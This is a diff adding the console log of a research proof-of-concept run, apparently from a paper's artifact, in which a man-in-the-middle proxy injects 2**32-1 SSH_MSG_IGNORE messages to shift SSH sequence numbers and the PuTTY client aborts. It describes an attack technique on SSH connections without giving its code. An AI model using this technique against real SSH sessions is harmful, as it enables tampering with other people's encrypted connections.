@@ -1,0 +1,47 @@
+
+--- SSH sequence number manipulation techniques PoC ---
+
+[i] This script can be used to reproduce the evaluation results presented in section 4.1 of the paper
+[i] The script will perform the following steps:
+	 1. Start OpenSSH 10.6p2 server on port 2200
+	 2. Select and start PoC proxy on port 2201
+	 3. Select and start an SSH client to connect to the PoC proxy
+[i] All container will run in --network host to allow for easy capturing via Wireshark on the lo interface
+[i] Make sure that ports 2200 and 2201 on the host are available and can be used by the containers
+
+[i] Note that all PoCs available will result in the connection terminating due to sequence number mismatch
+[i] This is expected and intended behaviour as these PoCs are designed to check wrap-around detection, timeouts, ...
+
+[+] Starting OpenSSH 10.6p2 server on port 2200
+[i] This script supports the following sequence number manipulations as PoC:
+	1) RcvIncrease
+	2) RcvDecrease
+	3) SndIncrease
+	4) SndDecrease
+[+] Selected PoC variant: 'RcvDecrease'
+[i] This script supports the following SSH client implementations:
+	1) AsyncSSH 2.13.2
+	2) Dropbear 2022.83
+	3) libssh 0.10.5
+	4) OpenSSH 9.4p1
+	5) OpenSSH 9.5p1
+	6) PuTTY 0.79
+	7) AsyncSSH 2.24.1 (latest)
+	8) Dropbear 2026.94 (latest)
+	9) libssh 0.12.2 (latest)
+	10) OpenSSH 10.6p2 (latest)
+	11) PuTTY 0.85 (latest)
+[+] Selected client implementation: 'PuTTY 0.85'
+--- Proof of Concept for RcvDecrease technique ---
+[+] WARNING: Connection failure will occur, this is expected as sequence numbers will not match.
+[+] MitM Proxy started. Listening on ('0.0.0.0', 2201) for incoming connections...
+[+] Accepted connection from: ('127.0.0.1', 45571)
+[+] Establishing new target connection to ('127.0.0.1', 2200).
+[+] Spawning new forwarding threads to handle client connection.
+[+] SSH_MSG_NEWKEYS sent by server identified!
+[+] Injecting 2**32 - 1 SSH_MSG_IGNORE messages to decrease C.Rcv by 1!
+  0%|          | 0/4294967295 [00:00<?, ?it/s]FATAL ERROR: Received unexpected packet when expecting ECDH reply, type 2 (SSH2_MSG_IGNORE)
+  0%|          | 74/4294967295 [00:00<8:06:51, 147029.13it/s]
+[!] Socket connection has been reset. Closing sockets.
+[+] Client terminated, PoC done
+[+] Stopping any remaining artifact containers
